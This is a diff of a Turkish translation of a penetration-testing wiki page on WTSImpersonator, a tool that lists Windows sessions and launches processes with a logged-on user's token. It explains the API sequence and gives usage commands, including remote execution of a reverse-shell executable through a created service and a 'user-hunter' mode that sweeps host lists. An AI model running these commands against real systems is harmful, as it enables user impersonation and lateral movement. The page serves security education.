@@ -1,51 +1,53 @@
-# WTS Impersonator
+# <span class="translation-source-anchor" id="wts-impersonator"></span>WTS Taklitçisi
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**WTSImpersonator**, Omri Baso tarafından geliştirilmiştir; `\\pipe\LSM_API_service` RPC named pipe üzerinden sunulan Windows Terminal Services API'lerini kullanarak oturum açmış session'ları enumerate eder ve seçilen kullanıcının token'ı ile bir process başlatır. Local enumeration ve execution'ın yanı sıra remote service-based workflow'ları da destekler.<sup>[[1]](#references)</sup>
+**WTSImpersonator**, Omri Baso tarafından geliştirilmiştir; Windows Terminal Services API'lerini, oturum açmış oturumları listelemek ve seçilen bir kullanıcının belirteciyle bir işlem başlatmak için `\\pipe\LSM_API_service` RPC adlı yönlendirilmiş iletişim noktası üzerinden kullanır. Yerel listeleme ve yürütmenin yanı sıra uzak, hizmet tabanlı iş akışlarını da destekler.<sup>[[1]](#references)</sup>
 
-## Temel işlevsellik
+## <span class="translation-source-anchor" id="core-functionality"></span>Temel işlevler
 
-Local execution flow aşağıdaki API sequence'ini kullanır:<sup>[[1]](#references)[[2]](#references)</sup>
+Yerel yürütme akışında aşağıdaki API dizisi kullanılır:<sup>[[1]](#references)[[2]](#references)</sup>
+
 ```text
 WTSEnumerateSessionsA → WTSQuerySessionInformationA → WTSQueryUserToken → CreateProcessAsUserW
 ```
-## Modüller ve kullanım
 
-- **Kullanıcıları listeleme:** Araç, local veya remote host üzerindeki session'ları listeleyebilir.
+## <span class="translation-source-anchor" id="modules-and-usage"></span>Modüller ve kullanım
 
-- Locally:
-```bash
-.\WTSImpersonator.exe -m enum
-```
-- Remotely, bir IP adresi veya hostname belirtin:
-```bash
-.\WTSImpersonator.exe -m enum -s 192.168.40.131
-```
+- **Kullanıcıları listeleme:** Araç, yerel veya uzak bir ana bilgisayardaki oturumları listeleyebilir.
 
-- **Komutları yürütme:** `exec` ve `exec-remote` modülleri bir service context gerektirir. Microsoft, `WTSQueryUserToken` işlevinin caller'ın `LocalSystem` olarak ve `SE_TCB_NAME` privilege ile çalışmasını gerektirdiğini belirtir.<sup>[[2]](#references)</sup>
+  - Locally:
+    ```bash
+    .\WTSImpersonator.exe -m enum
+    ```
+  - Uzak bir ana bilgisayar için IP adresi veya ana bilgisayar adı belirtin:
+    ```bash
+    .\WTSImpersonator.exe -m enum -s 192.168.40.131
+    ```
 
-- Local command execution:
-```bash
-.\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
-```
-- PsExec, testing amacıyla bir `LocalSystem` command prompt başlatabilir:
-```bash
-.\PsExec64.exe -accepteula -s cmd.exe
-```
+- **Komutları yürütme:** `exec` ve `exec-remote` modülleri bir hizmet bağlamı gerektirir. Microsoft'un belgelerine göre `WTSQueryUserToken` işlevini çağıran işlemin `SE_TCB_NAME` ayrıcalığıyla `LocalSystem` olarak çalışması gerekir.<sup>[[2]](#references)</sup>
 
-- **Remote command execution:** Remote mode, PsExec benzeri bir workflow ile target üzerinde bir service oluşturur ve bu nedenle söz konusu service'i install ve start etme rights gerektirir.<sup>[[1]](#references)</sup>
+  - Yerel komut yürütme:
+    ```bash
+    .\WTSImpersonator.exe -m exec -s 3 -c C:\Windows\System32\cmd.exe
+    ```
+  - PsExec, test için bir `LocalSystem` komut istemi başlatabilir:
+    ```bash
+    .\PsExec64.exe -accepteula -s cmd.exe
+    ```
 
-- Example:
-```bash
-.\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
-```
+- **Uzak komut yürütme:** Uzak mod, PsExec'e benzer bir iş akışında hedefte bir hizmet oluşturur; bu nedenle söz konusu hizmeti yükleme ve başlatma hakları gerekir.<sup>[[1]](#references)</sup>
 
-- **User hunting:** `user-hunter` module, bir host listesinde adı belirtilen kullanıcının session'ını arar ve sağlanan programı bu context'te execute etmeyi dener.<sup>[[1]](#references)</sup>
-- Usage example:
-```bash
-.\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
-```
+  - Example:
+    ```bash
+    .\WTSImpersonator.exe -m exec-remote -s 192.168.40.129 -c .\SimpleReverseShellExample.exe -sp .\WTSService.exe -id 2
+    ```
+
+- **Kullanıcı arama:** `user-hunter` modülü, belirtilen kullanıcının oturumunu bulmak için bir ana bilgisayar listesini tarar ve sağlanan programı bu bağlamda yürütmeyi dener.<sup>[[1]](#references)</sup>
+  - Kullanım örneği:
+    ```bash
+    .\WTSImpersonator.exe -m user-hunter -uh DOMAIN/USER -ipl .\IPsList.txt -c .\ExeToExecute.exe -sp .\WTServiceBinary.exe
+    ```
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
